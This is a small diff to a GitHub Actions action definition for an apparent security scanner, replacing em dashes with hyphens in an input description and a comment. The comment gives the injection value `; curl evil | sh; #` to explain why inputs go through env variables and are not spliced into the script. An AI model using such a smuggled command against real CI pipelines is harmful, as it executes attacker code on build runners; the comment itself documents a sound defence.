@@ -14,7 +14,7 @@ inputs:
     required: false
     default: "high"
   static:
-    description: "Static-only scan — skip the Docker sandbox (set true on runners without Docker)."
+    description: "Static-only scan - skip the Docker sandbox (set true on runners without Docker)."
     required: false
     default: "false"
   semantic-review:
@@ -52,7 +52,7 @@ runs:
       id: scan
       shell: bash
       # Every input goes through env, never a ${{ }} expression spliced into the
-      # script body — otherwise a value like `; curl evil | sh; #` in `path` or
+      # script body - otherwise a value like `; curl evil | sh; #` in `path` or
       # `extra-args` would execute on the runner.
       env:
         INPUT_PATH: ${{ inputs.path }}
